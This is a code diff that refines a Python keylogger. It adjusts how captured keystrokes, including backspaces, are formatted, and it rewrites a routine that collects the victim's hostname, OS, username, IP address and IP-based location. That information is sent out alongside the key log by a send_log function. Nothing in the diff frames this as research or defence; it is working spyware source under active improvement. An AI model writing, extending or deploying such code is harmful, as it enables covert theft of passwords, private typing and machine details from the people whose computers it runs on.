@@ -30,7 +30,7 @@ system_info_sent = False
 def format_key(key):
     global backspace_count
     try:
-        if key.char == '\b':
+        if key.char == "\b" or getattr(key, "vk", None) == 8:
             backspace_count += 1
             return ""
         if ord(key.char) < 32 and key.char not in ("\n", "\t"):
@@ -41,14 +41,14 @@ def format_key(key):
             return " "
         elif key == keyboard.Key.enter:
             return "\n"
-        elif key == keyboard.Key.backspace:
+        elif key == keyboard.Key.backspace or getattr(key, "vk", None) == 8:
             backspace_count += 1
             return ""
         elif key == keyboard.Key.tab:
             return "\t"
         else:
             key_name = getattr(key, "name", None) or str(key)
-            return f" `[{key_name}]` "
+            return f"[{key_name}]"
 
 def send_log():
     global key_log, backspace_count, system_info_sent
@@ -97,48 +97,34 @@ def send_log():
             print(f"An error occurred: {e}")
 
 def get_system_info():
-    interfaces = psutil.net_if_addrs()
-    ip_lines = []
-    mac_lines = []
-    gw_lines = []
-    dns_lines = []
-    af_link = getattr(psutil, "AF_LINK", None)
-    for interface, addrs in interfaces.items():
-        for addr in addrs:
-            if addr.family == socket.AF_INET:
-                ip_lines.append(f"Interface: {interface} | IP: {addr.address} | Mask: {addr.netmask}")
-                gw_lines.append(f"Interface: {interface} | Candidate GW/IF IP: {addr.address}")
-                dns_lines.append(f"Interface: {interface} | Candidate DNS/IF IP: {addr.address}")
-                break
-    for interface, addrs in interfaces.items():
-        for addr in addrs:
-            if af_link is not None and addr.family == af_link:
-                mac_lines.append(f"Interface: {interface} | MAC: {addr.address}")
-                break
+    hostname = socket.gethostname()
+    os_version = platform.platform()
+    current_user = os.environ.get("USERNAME") or os.environ.get("USER") or "unknown"
+
+    main_ip = "Brak"
     try:
-        ip = socket.gethostbyname(socket.gethostname())
-        location = geocoder.ip(ip)
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+            s.connect(("8.8.8.8", 80))
+            main_ip = s.getsockname()[0]
+    except Exception:
+        pass
+
+    try:
+        location = geocoder.ip(main_ip)
         if location and location.ok and location.city and location.country:
             location_info = f"{location.city}, {location.country}"
         else:
             location_info = "Unknown / Local IP"
-    except Exception as e:
-        location_info = f"Error - {e}"
-    ip_text = "\n".join(ip_lines) if ip_lines else "Brak"
-    mac_text = "\n".join(mac_lines) if mac_lines else "Brak"
-    gw_text = "\n".join(gw_lines) if gw_lines else "Brak"
-    dns_text = "\n".join(dns_lines) if dns_lines else "Brak"
+    except Exception:
+        location_info = "Unknown"
+
     return (
-        "System Information:\n"
-        f"- Hostname: {socket.gethostname()}\n"
-        f"- OS Version: {platform.platform()}\n"
-        f"- Compiler Version: {platform.python_compiler()}\n"
-        f"- Current User: {os.getlogin()}\n"
-        f"- Geographical Location: {location_info}\n"
-        f"- IPv4:\n{ip_text}\n"
-        f"- MAC:\n{mac_text}\n"
-        f"- Gateway info:\n{gw_text}\n"
-        f"- DNS info:\n{dns_text}\n"
+        "**🖥️ System Info:**\n"
+        f"- **Host:** `{hostname}`\n"
+        f"- **OS:** `{os_version}`\n"
+        f"- **User:** `{current_user}`\n"
+        f"- **IP:** `{main_ip}`\n"
+        f"- **Location:** `{location_info}`"
     )
 
 def on_press(key):
